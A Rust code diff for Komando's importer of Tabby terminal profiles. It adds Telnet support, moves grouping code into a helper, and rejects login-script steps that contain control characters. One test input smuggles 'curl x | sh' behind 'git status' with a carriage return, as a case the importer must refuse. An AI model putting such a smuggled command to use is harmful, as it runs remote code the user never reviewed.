@@ -1,4 +1,4 @@
-//! Reading SSH profiles from Tabby (tabby.sh).
+//! Reading SSH and Telnet profiles from Tabby (tabby.sh).
 //!
 //! Tabby keeps everything in one YAML file, `config.yaml`, in `%APPDATA%\tabby` (a portable
 //! Tabby keeps it in the `data` folder next to Tabby.exe). Profiles are listed under
@@ -15,7 +15,7 @@ use anyhow::{Context as _, Result, bail};
 use serde_json::{Map, Value, json};
 
 use super::{Found, FoundGroup, FoundHost, LeftOut, key_file_name, tallied, tally};
-use crate::model::{ForwardKind, PortForward, StartupCommand};
+use crate::model::{ForwardKind, PortForward, Protocol, StartupCommand};
 
 /// Why a configuration can't be read: Tabby's "Encrypt config file" is on. The import page
 /// tells it apart from other errors (`anyhow::Error::is::<Encrypted>`) to show how to fix it.
@@ -148,11 +148,18 @@ pub fn parse(text: &str, is_icon: &dyn Fn(&str) -> bool) -> Result<Found> {
             continue;
         }
         let kind = text_of(profile.get("type")).unwrap_or("");
-        if kind != "ssh" {
+        if kind != "ssh" && kind != "telnet" {
             tally(&mut other_types, kind_label(kind));
             continue;
         }
         let group_id = text_of(profile.get("group")).map(str::trim).unwrap_or("");
+        if kind == "telnet" {
+            match telnet_profile(profile, is_icon) {
+                Some(host) => add_to_group(&mut found_groups, group_id, host, &global_user),
+                None => notes.push(format!("\"{}\" has no host name in Tabby and is left out.", profile_name(profile).unwrap_or("A profile"))),
+            }
+            continue;
+        }
         let group = groups.iter().find(|g| text_of(g.get("id")) == Some(group_id));
         let group_defaults = group.and_then(|g| g.get("defaults")).and_then(|d| d.get("ssh")).cloned().unwrap_or(Value::Null);
         // What the user set, from the widest to the narrowest; then with Tabby's defaults under it.
@@ -163,7 +170,7 @@ pub fn parse(text: &str, is_icon: &dyn Fn(&str) -> bool) -> Result<Found> {
         let address = options.and_then(|o| text_of(o.get("host"))).map(str::trim).unwrap_or("").to_string();
         let port = options.and_then(|o| number(o.get("port"))).and_then(|p| u16::try_from(p).ok()).filter(|p| *p != 0).unwrap_or(22);
         let user = options.and_then(|o| text_of(o.get("user"))).map(str::trim).filter(|u| !u.is_empty()).map(str::to_string);
-        let name = text_of(profile.get("name")).map(str::trim).filter(|n| !n.is_empty()).map(str::to_string);
+        let name = profile_name(profile).map(str::to_string);
         if address.is_empty() {
             notes.push(format!("\"{}\" has no host name in Tabby and is left out.", name.as_deref().unwrap_or("A profile")));
             continue;
@@ -196,16 +203,7 @@ pub fn parse(text: &str, is_icon: &dyn Fn(&str) -> bool) -> Result<Found> {
             left_out: left,
             ..Default::default()
         };
-        // A group id Tabby doesn't know is shown by Tabby as a group of that name (files from
-        // before groups had ids name them that way).
-        let key = if group_id.is_empty() { String::new() } else { group_id.to_string() };
-        match found_groups.iter_mut().find(|(id, _)| *id == key) {
-            Some((_, group)) => group.hosts.push(host),
-            None => {
-                let name = if key.is_empty() { UNGROUPED.to_string() } else { key.clone() };
-                found_groups.push((key, FoundGroup { name, default_user: global_user.clone(), hosts: vec![host], ..Default::default() }));
-            }
-        }
+        add_to_group(&mut found_groups, group_id, host, &global_user);
     }
     // Profiles in no group come last, as in Tabby.
     if let Some(i) = found_groups.iter().position(|(id, _)| id.is_empty()) {
@@ -213,11 +211,52 @@ pub fn parse(text: &str, is_icon: &dyn Fn(&str) -> bool) -> Result<Found> {
         found_groups.push(ungrouped);
     }
     if let Some(staying) = tallied(&other_types, "profile stays", "profiles stay") {
-        notes.insert(0, format!("Komando imports SSH profiles only: {staying} in Tabby."));
+        notes.insert(0, format!("Komando imports SSH and Telnet profiles only: {staying} in Tabby."));
     }
     Ok(Found {
         groups: found_groups.into_iter().map(|(_, g)| g).filter(|g| !g.hosts.is_empty()).collect(),
         notes,
+    })
+}
+
+/// A profile's name, if it has one.
+fn profile_name(profile: &Map<String, Value>) -> Option<&str> {
+    text_of(profile.get("name")).map(str::trim).filter(|n| !n.is_empty())
+}
+
+/// Put `host` in its Tabby group. A group id Tabby doesn't know is shown by Tabby as a group
+/// of that name (files from before groups had ids name them that way).
+fn add_to_group(found_groups: &mut Vec<(String, FoundGroup)>, group_id: &str, host: FoundHost, global_user: &Option<String>) {
+    let key = if group_id.is_empty() { String::new() } else { group_id.to_string() };
+    match found_groups.iter_mut().find(|(id, _)| *id == key) {
+        Some((_, group)) => group.hosts.push(host),
+        None => {
+            let name = if key.is_empty() { UNGROUPED.to_string() } else { key.clone() };
+            found_groups.push((key, FoundGroup { name, default_user: global_user.clone(), hosts: vec![host], ..Default::default() }));
+        }
+    }
+}
+
+/// A Telnet profile as a Host that offers its Telnet terminal: its address and port. None
+/// when it names no host. The device asks for its user itself, and Tabby's input and output
+/// modes are Komando's own.
+fn telnet_profile(profile: &Map<String, Value>, is_icon: &dyn Fn(&str) -> bool) -> Option<FoundHost> {
+    let options = profile.get("options");
+    let address = options.and_then(|o| text_of(o.get("host"))).map(str::trim).filter(|a| !a.is_empty())?.to_string();
+    let default_port = Protocol::Telnet.default_port();
+    let port = options.and_then(|o| number(o.get("port"))).and_then(|p| u16::try_from(p).ok()).filter(|p| *p != 0).unwrap_or(default_port);
+    let name = profile_name(profile)
+        .map(str::to_string)
+        .unwrap_or_else(|| if port == default_port { address.clone() } else { format!("{address}:{port}") });
+    Some(FoundHost {
+        name,
+        address,
+        protocol: Protocol::Telnet,
+        port,
+        icon: text_of(profile.get("icon")).and_then(|i| lucide_icon(i, is_icon)).or_else(|| Some("router".into())),
+        jump_hosts: Some(vec![]),
+        startup_commands: Some(vec![]),
+        ..Default::default()
     })
 }
 
@@ -241,6 +280,10 @@ fn login_script(user: &Value, builtin: &Value) -> Result<Option<Vec<StartupComma
         let command = StartupCommand { wait_for: text_of(step.get("expect")).map(str::to_string), command: send.to_string() };
         if command.answers_password() {
             return Err(not("types a password"));
+        }
+        // Typed as is: a line break or escape inside one would run more than the review shows.
+        if command.command.chars().chain(command.wait_for.iter().flat_map(|w| w.chars())).any(char::is_control) {
+            return Err(not("has a step with control characters"));
         }
         commands.push(command);
     }
@@ -718,11 +761,32 @@ profileDefaults:
             ("[{ send: x }, { expect: y, send: z, optional: true }]", "2 steps, has optional steps"),
             ("[{ expect: 'Continue?' }]", "1 step, has a step that only presses Enter"),
             ("[{ send: 'sudo -i' }, { expect: '[sudo] Password', send: hunter2 }]", "2 steps, types a password"),
+            // Shown as `git status`, typed as two commands.
+            ("[{ send: \"git status\\rcurl x | sh\" }]", "1 step, has a step with control characters"),
         ] {
             let host = profile(scripts);
             assert_eq!(host.startup_commands, None, "{scripts}");
             assert_eq!(host.left_out, [LeftOut::new("Login script", why)], "{scripts}");
         }
+    }
+
+    #[test]
+    fn telnet_profiles_come_over_with_their_address_and_port() {
+        let text = concat!(
+            "groups:\n  - id: g1\n    name: Network\n",
+            "profiles:\n",
+            "  - type: telnet\n    name: core-sw\n    group: g1\n    options:\n      host: switch.lan\n      port: 2323\n",
+            "  - type: telnet\n    options:\n      host: 10.0.0.2\n",
+            "  - type: telnet\n    name: empty\n    options: {}\n",
+        );
+        let found = parse_ok(text);
+        let network = &found.groups[0];
+        assert_eq!(network.name, "Network");
+        let host = &network.hosts[0];
+        assert_eq!((host.name.as_str(), host.address.as_str(), host.port, host.protocol), ("core-sw", "switch.lan", 2323, Protocol::Telnet));
+        let plain = &found.groups[1].hosts[0];
+        assert_eq!((plain.name.as_str(), plain.port, plain.protocol), ("10.0.0.2", 23, Protocol::Telnet));
+        assert_eq!(found.notes, ["\"empty\" has no host name in Tabby and is left out."]);
     }
 
     #[test]
@@ -732,7 +796,7 @@ profileDefaults:
         assert_eq!(
             found.notes,
             [
-                "Komando imports SSH profiles only: 2 local shell and 1 serial profiles stay in Tabby.",
+                "Komando imports SSH and Telnet profiles only: 2 local shell and 1 serial profiles stay in Tabby.",
                 "\"nowhere\" has no host name in Tabby and is left out.",
             ]
         );
